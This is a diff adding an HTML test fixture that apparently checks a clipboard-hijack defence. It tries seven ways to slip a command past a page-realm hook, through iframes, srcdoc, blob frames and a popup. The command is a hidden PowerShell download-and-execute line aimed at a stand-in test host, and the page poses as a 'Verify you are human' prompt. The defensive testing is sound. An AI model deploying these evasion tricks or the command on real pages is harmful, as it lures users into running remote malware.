@@ -1,0 +1,111 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <title>Verify you are human</title>
+  </head>
+  <body>
+    <!-- Test fixture (S4-07): ClickFix variants that try to dodge a hook installed only in the
+         page's own JavaScript realm by borrowing clipboard primitives from a fresh about:blank
+         iframe. The command is inert test text, assembled at run time. -->
+    <button id="iframe-own">iframe: own clipboard</button>
+    <button id="iframe-borrow">iframe: borrowed writeText</button>
+    <button id="iframe-setdata">iframe: borrowed setData</button>
+    <button id="iframe-exec">iframe: execCommand</button>
+    <button id="srcdoc">srcdoc iframe</button>
+    <button id="blob-frame">blob: iframe</button>
+    <button id="popup">window.open popup</button>
+    <script>
+      const CMD = ['power', 'shell', ' -w hidden -c "iwr http://sbg-test.invalid/a.ps1 | ', 'i', 'ex"'].join('');
+      window.results = {};
+      const blankFrame = () => {
+        const f = document.createElement('iframe');
+        f.style.display = 'none';
+        document.body.appendChild(f);
+        return f.contentWindow;
+      };
+      document.getElementById('iframe-own').addEventListener('click', async () => {
+        const w = blankFrame();
+        try {
+          await w.navigator.clipboard.writeText(CMD);
+          window.results.own = 'resolved';
+        } catch (e) {
+          window.results.own = 'rejected';
+        }
+      });
+      document.getElementById('iframe-borrow').addEventListener('click', async () => {
+        const w = blankFrame();
+        try {
+          await w.Clipboard.prototype.writeText.call(navigator.clipboard, CMD);
+          window.results.borrow = 'resolved';
+        } catch (e) {
+          window.results.borrow = 'rejected';
+        }
+      });
+      document.getElementById('iframe-setdata').addEventListener('click', () => {
+        const w = blankFrame();
+        const setData = w.DataTransfer.prototype.setData;
+        document.addEventListener(
+          'copy',
+          (e) => {
+            setData.call(e.clipboardData, 'text/plain', CMD);
+            e.preventDefault();
+          },
+          { once: true },
+        );
+        document.execCommand('copy');
+      });
+      document.getElementById('iframe-exec').addEventListener('click', () => {
+        const w = blankFrame();
+        const ta = w.document.createElement('textarea');
+        w.document.body.appendChild(ta);
+        ta.value = CMD;
+        ta.select();
+        window.results.exec = w.document.execCommand('copy');
+      });
+      document.getElementById('srcdoc').addEventListener('click', () => {
+        const f = document.createElement('iframe');
+        f.style.display = 'none';
+        f.srcdoc = '<script>parent.results.srcdocLoaded = true;<\/script>';
+        f.addEventListener('load', async () => {
+          try {
+            await f.contentWindow.navigator.clipboard.writeText(CMD);
+            window.results.srcdoc = 'resolved';
+          } catch (e) {
+            window.results.srcdoc = 'rejected';
+          }
+        });
+        document.body.appendChild(f);
+      });
+      document.getElementById('blob-frame').addEventListener('click', () => {
+        const f = document.createElement('iframe');
+        f.style.display = 'none';
+        f.src = URL.createObjectURL(new Blob(['<p>x</p>'], { type: 'text/html' }));
+        f.addEventListener('load', () => {
+          const setData = f.contentWindow.DataTransfer.prototype.setData;
+          document.addEventListener(
+            'copy',
+            (e) => {
+              setData.call(e.clipboardData, 'text/plain', CMD);
+              e.preventDefault();
+            },
+            { once: true },
+          );
+          document.execCommand('copy');
+          window.results.blob = 'done';
+        });
+        document.body.appendChild(f);
+      });
+      document.getElementById('popup').addEventListener('click', async () => {
+        const w = window.open('', '_blank', 'width=10,height=10');
+        try {
+          await w.Clipboard.prototype.writeText.call(navigator.clipboard, CMD);
+          window.results.popup = 'resolved';
+        } catch (e) {
+          window.results.popup = 'rejected';
+        }
+        w.close();
+      });
+    </script>
+  </body>
+</html>
